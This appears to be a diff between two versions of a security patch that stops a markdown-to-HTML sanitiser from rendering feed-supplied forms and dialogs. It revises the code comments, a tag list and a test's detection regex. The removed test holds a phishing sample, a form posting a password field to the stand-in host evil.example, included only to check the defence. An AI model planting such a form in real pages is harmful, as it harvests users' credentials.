@@ -7,46 +7,35 @@ DOMPurify's default allowlist keeps form elements, so a feed-supplied
 <form action=...> survived sanitisation as a working form - a phishing box
 posting wherever its author pointed it, no script needed. Descriptions are
 prose; there is no legitimate form in them to lose.
----
- src/helpers/utils.ts           |  3 +++
- tests/helpers/markdown.test.ts | 10 ++++++++++
- 2 files changed, 13 insertions(+)
 
 diff --git a/src/helpers/utils.ts b/src/helpers/utils.ts
-index 6e75012..01ec94d 100644
+index cc684556a321e2488a8a18afb428b8683cfe061d..5c091edba93dc9fd00b457b030146836fa0be3dd 100644
 --- a/src/helpers/utils.ts
 +++ b/src/helpers/utils.ts
-@@ -676,6 +676,9 @@ export const markdownToHtml = function (text: string): string {
-   // Metadata can carry attacker-controlled HTML that reaches v-html; SANITIZE_NAMED_PROPS also blocks DOM clobbering
-   return markdownPurifier.sanitize(marked(source, { breaks: true }) as string, {
-     SANITIZE_NAMED_PROPS: true,
-+    // DOMPurify's default allowlist keeps form controls, and a feed-supplied
-+    // <form> posting to an attacker's URL is a phishing box, not formatting
-+    FORBID_TAGS: ["form", "input", "button", "select", "textarea", "dialog"],
-   });
- };
+@@ -699,6 +699,7 @@ const NON_TEXT_TAGS = [
+   "option",
+   "optgroup",
+   "textarea",
++  "dialog",
+   "style",
+ ];
  
 diff --git a/tests/helpers/markdown.test.ts b/tests/helpers/markdown.test.ts
-index 6c57167..ee71fc0 100644
+index 0a7d6f94d3fe458ab3bd7ed821091743ecabbeba..3f3740badcee5d74a25488992ff8d519bd6504b3 100644
 --- a/tests/helpers/markdown.test.ts
 +++ b/tests/helpers/markdown.test.ts
-@@ -25,6 +25,16 @@ describe("markdownToHtml", () => {
-     expect(html).not.toContain("<script>");
-   });
+@@ -139,12 +139,12 @@ describe.each([
+     const html = render(
+       "Intro\n\n<form><input name=a><textarea>t</textarea>" +
+         "<select><optgroup><option>o</option></optgroup></select>" +
+-        "<button>Go</button></form>",
++        "<button>Go</button></form><dialog open>Modal</dialog>",
+     );
  
-+  it("refuses to render a form", () => {
-+    // a feed-supplied form posting elsewhere is a phishing box; DOMPurify's
-+    // default allowlist would let it through
-+    const html = markdownToHtml(
-+      '<form action="https://evil.example"><input name="password"></form>',
-+    );
-+    expect(html).not.toContain("<form");
-+    expect(html).not.toContain("<input");
-+  });
-+
-   it("drops a javascript: link", () => {
-     expect(markdownToHtml("[x](javascript:alert(1))")).not.toContain(
-       "javascript:",
--- 
-2.43.0
-
+     expect(html).toContain("<p>Intro</p>");
+     expect(html).not.toMatch(
+-      /<(form|input|textarea|select|optgroup|option|button)\b/,
++      /<(form|input|textarea|select|optgroup|option|button|dialog)\b/,
+     );
+   });
+ });
